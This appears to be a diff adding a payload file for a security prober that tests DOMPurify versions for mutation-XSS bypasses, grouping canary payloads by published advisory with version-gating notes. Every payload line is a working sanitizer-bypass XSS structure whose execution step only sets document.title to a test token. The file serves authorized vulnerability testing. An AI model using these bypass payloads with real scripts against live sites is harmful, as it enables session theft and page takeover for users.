@@ -1,0 +1,61 @@
+# mXSS bypass canaries — canary-only execution
+#
+# Format: lines starting with `#` are comments. A line `# @group <id>` starts
+# a group; every following non-empty, non-comment line is one canary in that
+# group until the next `# @group` line. The prober substitutes the run canary
+# token for `__CANARY__` before testing.
+#
+# Execution primitive: document.title is set to the run token. Nothing is
+# exfiltrated, nothing is fetched to an external collector, nothing touches
+# another user's data. The mutation structure of each canary is taken verbatim
+# from the published advisory; only the original alert(1) is replaced with the
+# canary, because the test is whether the parser mutates, not whether an alert
+# fires.
+#
+# Groups run only when the version gate in SKILL.md mx.3 authorizes them.
+# - nesting-47875: CVE-2024-47875 / GHSA-gx9m-whjm-85jf, DOMPurify <3.1.3
+#   (<2.5.0 on the 2.x line), nesting-based mXSS, IcesFont via Cure53, Oct 2024.
+# - generic-mxss: neighbouring controls, run only alongside a matched
+#   version-gated row on the same vulnerable sanitizer, never as a standalone
+#   sweep against an unlisted sanitizer. Folded in from published references:
+#   MathML <mglyph> table variant and nested <template> (AboutSecurity
+#   xss-bypass-and-types.md; the mglyph variant also appears in MyuriKanao
+#   11-bypass.md — listed once, deduplicated), SVG <animate>/<set onbegin>
+#   events (MyuriKanao 11-bypass.md). All converted to canary-marker form
+#   (document.title = run token); the sources' alert(1) is never used.
+# - recontext-3.3.2: CVE-2026-65914 / GHSA-h8r8-wccr-v5f2, DOMPurify <3.3.2,
+#   mXSS via re-contextualization, Fluid Attacks, advisory 2026-03-27. Runs
+#   only when mx.2 found a re-contextualization sink, with --wrapper set to
+#   the wrapper the application uses (script, xmp, iframe, noembed, noframes,
+#   noscript). The closing sequence hides inside an img alt attribute (the
+#   advisory PoC: <img src=x alt="</xmp><img src=x onerror=alert(1)>">);
+#   DOMPurify keeps the attribute, and the second parse inside the wrapper
+#   re-reads the closing sequence as markup. NOTE (live-tested 2026-11-23):
+#   in a browser harness Chrome's serializer escapes '<' in attribute
+#   values, so the PoC does not fire even on vulnerable versions — the
+#   group is decisive only when the target sanitizes server-side (e.g.
+#   jsdom) where the sequence survives literally. A browser-harness
+#   negative is inconclusive for this group, not proof of patched.
+# - is-attr-3.2.1: DOMPurify 3.2.1 non-default-config bypass, Yaniv Nizry,
+#   Dec 2024. Runs only when mx.2 confirmed ALLOWED_ATTR contains 'is' and
+#   CUSTOM_ELEMENT_HANDLING is configured; on a default config it is N/A.
+#
+# @group nesting-47875
+<form><math><mtext></form><form><mglyph><svg><mtext><style><img src=x onerror=document.title='__CANARY__'>
+# @group generic-mxss
+<noscript><p title="</noscript><img src=x onerror=document.title='__CANARY__'>">
+<style><img src=x onerror=document.title='__CANARY__'></style>
+<svg><foreignObject><img src=x onerror=document.title='__CANARY__'></foreignObject></svg>
+<math><mtext><table><mglyph><style><!--</style><img src=x onerror=document.title='__CANARY__'>
+<template><div><style></template><img src=x onerror=document.title='__CANARY__'>
+<svg><animate onbegin=document.title='__CANARY__'>
+<svg><set onbegin=document.title='__CANARY__'>
+# @group recontext-3.3.2
+<img src=x alt="</script><img src=x onerror=document.title='__CANARY__'>">
+<img src=x alt="</xmp><img src=x onerror=document.title='__CANARY__'>">
+<img src=x alt="</iframe><img src=x onerror=document.title='__CANARY__'>">
+<img src=x alt="</noembed><img src=x onerror=document.title='__CANARY__'>">
+<img src=x alt="</noframes><img src=x onerror=document.title='__CANARY__'>">
+<img src=x alt="</noscript><img src=x onerror=document.title='__CANARY__'>">
+# @group is-attr-3.2.1
+<math><foo style>a<foo bar="><img src=x onerror=document.title='__CANARY__'>"></foo></math>
